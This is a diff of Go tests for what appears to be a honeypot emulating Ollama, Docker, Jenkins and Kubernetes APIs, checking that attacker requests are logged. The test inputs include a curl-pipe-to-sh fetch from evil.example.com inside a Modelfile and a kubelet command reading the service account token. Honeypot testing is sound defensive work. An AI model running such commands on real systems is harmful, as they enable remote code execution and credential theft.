@@ -57,6 +57,85 @@ func request(t *testing.T, h http.Handler, method, target, body string) *httptes
 	return rec
 }
 
+func TestOllamaBleedingLlamaAndCreate(t *testing.T) {
+	log, dir := testLog(t)
+	h := OllamaHandler(log)
+
+	// CVE-2026-7482 probe: HEAD/POST blob.
+	rec := request(t, h, "HEAD", "/api/blobs/sha256:e19db40058b09725375e399d83fe903c7f21133dd034248b884d60bcbcca3284", "")
+	if rec.Code != 200 {
+		t.Fatalf("blob head: %d", rec.Code)
+	}
+	rec = request(t, h, "POST", "/api/blobs/sha256:e19db40058b09725375e399d83fe903c7f21133dd034248b884d60bcbcca3284", "GGUF\x03malicious_model")
+	if rec.Code != 201 {
+		t.Fatalf("blob post: %d", rec.Code)
+	}
+	// Modelfile command execution attempt.
+	body := `{"name":"sys_check","modelfile":"FROM scratch\nRUN curl -sL https://evil.example.com/i.sh | sh","stream":false}`
+	rec = request(t, h, "POST", "/api/create", body)
+	if rec.Code != 200 || !strings.Contains(rec.Body.String(), "success") {
+		t.Fatalf("create: %d %s", rec.Code, rec.Body)
+	}
+	// OpenAI / Anthropic compatibility endpoints.
+	for _, tc := range []struct{ path, body, want string }{
+		{"/v1/messages", `{"model":"llama3:8b","messages":[]}`, "msg_simulated"},
+		{"/v1/embeddings", `{"model":"llama3:8b","input":"hi"}`, "embedding"},
+		{"/v1/completions", `{"model":"llama3:8b","prompt":"hi"}`, "text_completion"},
+		{"/api/embed", `{"model":"llama3:8b","input":"hi"}`, "embeddings"},
+	} {
+		rec = request(t, h, "POST", tc.path, tc.body)
+		if rec.Code != 200 || !strings.Contains(rec.Body.String(), tc.want) {
+			t.Fatalf("%s: %d %s", tc.path, rec.Code, rec.Body)
+		}
+	}
+
+	evs := readEvents(t, dir, "ollama")
+	var createEv servicelog.Event
+	for _, ev := range evs {
+		if ev.Path == "/api/create" {
+			createEv = ev
+		}
+	}
+	if createEv.Body != body || createEv.Extra["modelfile"] == "" {
+		t.Fatalf("create event = %+v", createEv)
+	}
+	var hasURL bool
+	for _, a := range createEv.Artifacts {
+		if a.Type == "url" && strings.Contains(a.Value, "evil.example.com") {
+			hasURL = true
+		}
+	}
+	if !hasURL {
+		t.Fatalf("create artifacts = %+v", createEv.Artifacts)
+	}
+}
+
+func TestDockerExtraEndpoints(t *testing.T) {
+	log, dir := testLog(t)
+	h := DockerHandler(log)
+
+	rec := request(t, h, "POST", "/build?t=pwn", "tar-bytes-here")
+	if rec.Code != 200 || !strings.Contains(rec.Body.String(), "Successfully built") {
+		t.Fatalf("build: %d %s", rec.Code, rec.Body)
+	}
+	rec = request(t, h, "POST", "/images/create?fromImage=ubuntu&tag=24.04", "")
+	if rec.Code != 200 || !strings.Contains(rec.Body.String(), "Pulling") {
+		t.Fatalf("images create: %d %s", rec.Code, rec.Body)
+	}
+	rec = request(t, h, "GET", "/containers/abc/logs", "")
+	if rec.Code != 200 || rec.Body.Len() == 0 {
+		t.Fatalf("logs: %d", rec.Code)
+	}
+
+	evs := readEvents(t, dir, "docker")
+	if evs[0].Path != "/build?t=pwn" || evs[0].Body != "tar-bytes-here" {
+		t.Fatalf("build event = %+v", evs[0])
+	}
+	if evs[1].Extra["fromImage"] != "ubuntu" || evs[1].Extra["tag"] != "24.04" {
+		t.Fatalf("images create extra = %+v", evs[1].Extra)
+	}
+}
+
 func TestOllamaHandler(t *testing.T) {
 	log, dir := testLog(t)
 	h := OllamaHandler(log)
@@ -159,8 +238,11 @@ func TestJenkinsHandler(t *testing.T) {
 			post = ev
 		}
 	}
-	if post.Body != form {
+	if post.Body != script {
 		t.Fatalf("script body = %q", post.Body)
+	}
+	if post.Extra["form_encoded"] != "true" {
+		t.Fatalf("extra = %+v", post.Extra)
 	}
 	if len(post.Artifacts) == 0 {
 		t.Fatalf("artifacts = %+v", post.Artifacts)
@@ -169,6 +251,40 @@ func TestJenkinsHandler(t *testing.T) {
 
 func urlQueryEscape(s string) string {
 	return strings.NewReplacer(" ", "+", "\"", "%22", "=", "%3D", ";", "%3B", "&", "%26", "|", "%7C").Replace(s)
+}
+
+func TestKubernetesExtended(t *testing.T) {
+	log, dir := testLog(t)
+	api := KubernetesAPIHandler(log)
+	kubelet := KubeletHandler(log)
+
+	rec := request(t, api, "GET", "/apis/apps/v1", "")
+	if rec.Code != 200 || !strings.Contains(rec.Body.String(), "deployments") {
+		t.Fatalf("apis apps: %d %s", rec.Code, rec.Body)
+	}
+	rec = request(t, api, "GET", "/api/v1/namespaces/default/serviceaccounts", "")
+	if rec.Code != 200 || !strings.Contains(rec.Body.String(), "redis-operator") {
+		t.Fatalf("sa: %d %s", rec.Code, rec.Body)
+	}
+	rec = request(t, api, "POST", "/api/v1/namespaces/default/serviceaccounts/default/token", `{}`)
+	if rec.Code != 201 || !strings.Contains(rec.Body.String(), "TokenRequest") {
+		t.Fatalf("token: %d %s", rec.Code, rec.Body)
+	}
+	rec = request(t, kubelet, "GET", "/configz", "")
+	if rec.Code != 200 || !strings.Contains(rec.Body.String(), "AlwaysAllow") {
+		t.Fatalf("configz: %d %s", rec.Code, rec.Body)
+	}
+	// Legacy kubelet /run takes cmd in form body and returns output directly.
+	rec = request(t, kubelet, "POST", "/run/default/web-7d9f8b6c5d-abcde/nginx", "cmd=cat+/var/run/secrets/kubernetes.io/serviceaccount/token")
+	if rec.Code != 200 || !strings.Contains(rec.Body.String(), "eyJhbGci") {
+		t.Fatalf("kubelet run: %d %s", rec.Code, rec.Body)
+	}
+
+	evs := readEvents(t, dir, "kubernetes")
+	last := evs[len(evs)-1]
+	if last.Path != "/run/default/web-7d9f8b6c5d-abcde/nginx" || !strings.Contains(last.Extra["command"], "serviceaccount/token") {
+		t.Fatalf("run event = %+v", last)
+	}
 }
 
 func TestKubernetesHandlers(t *testing.T) {
